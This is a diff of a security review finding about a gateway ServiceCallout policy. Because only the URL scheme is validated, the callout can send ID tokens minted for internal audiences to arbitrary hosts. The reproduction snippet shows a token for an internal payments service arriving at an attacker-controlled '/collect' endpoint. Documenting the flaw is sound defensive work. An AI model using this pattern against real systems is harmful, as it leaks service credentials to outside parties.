@@ -29,7 +29,7 @@ Provision only checks that `target_url` starts with `http://` or `https://` (`se
 This is independent of SRV-01: even if fragments are restricted to `apigeecompat` handlers, both modules would be on the allowlist and keep this behaviour.
 
 ## Reproduction
-Overlay test `TestPOC_CalloutAudience` (`scratchpad/review-POL/poc_test.go`), with `newIDTokenSource` replaced by a stub that records the audience:
+Scratch test, with `newIDTokenSource` replaced by a stub that records the audience:
 ```
 s := &ServiceCallout{TargetURL: attackerSrv.URL + "/collect", Audience: "https://payments-internal.example.com"}
 => minted aud="https://payments-internal.example.com"; attacker server received Authorization="Bearer token-for-https://payments-internal.example.com"
